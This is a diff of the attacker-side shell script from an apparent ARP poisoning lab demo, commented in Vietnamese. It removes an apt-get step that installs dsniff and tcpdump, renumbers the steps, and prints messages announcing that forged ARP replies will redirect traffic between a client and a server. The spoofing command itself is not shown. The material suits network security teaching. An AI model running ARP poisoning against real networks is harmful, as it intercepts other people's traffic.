@@ -10,24 +10,19 @@ echo "════════════════════════�
 echo "   ARP POISONING DEMO — ATTACKER SIDE"
 echo "════════════════════════════════════════════"
 
-# ── Bước 1: cài tool ──────────────────────────────────────────────
+# ── Bước 1: xem ARP cache hiện tại (chưa poison) ─────────────────
 echo ""
-echo "[1/4] Cài arpspoof và tcpdump..."
-apt-get update -qq && apt-get install -y -qq dsniff tcpdump
-
-# ── Bước 2: xem ARP cache hiện tại (chưa poison) ─────────────────
-echo ""
-echo "[2/4] ARP cache hiện tại (chưa bị poison):"
+echo "[1/3] ARP cache hiện tại (chưa bị poison):"
 arp -n
 
-# ── Bước 3: bật IP forwarding ─────────────────────────────────────
+# ── Bước 2: bật IP forwarding ─────────────────────────────────────
 echo ""
-echo "[3/4] Kiểm tra IP forwarding..."
+echo "[2/3] Kiểm tra IP forwarding..."
 echo "     ip_forward = $(cat /proc/sys/net/ipv4/ip_forward)"
 
-# ── Bước 4: gửi ARP Reply giả liên tục ───────────────────────────
+# ── Bước 3: gửi ARP Reply giả liên tục ───────────────────────────
 echo ""
-echo "[4/4] Bắt đầu ARP Poisoning..."
+echo "[3/3] Bắt đầu ARP Poisoning..."
 echo "     → Nói với client  ($CLIENT_IP): MAC của server là của TÔI"
 echo "     → Nói với server  ($SERVER_IP): MAC của client là của TÔI"
 echo ""
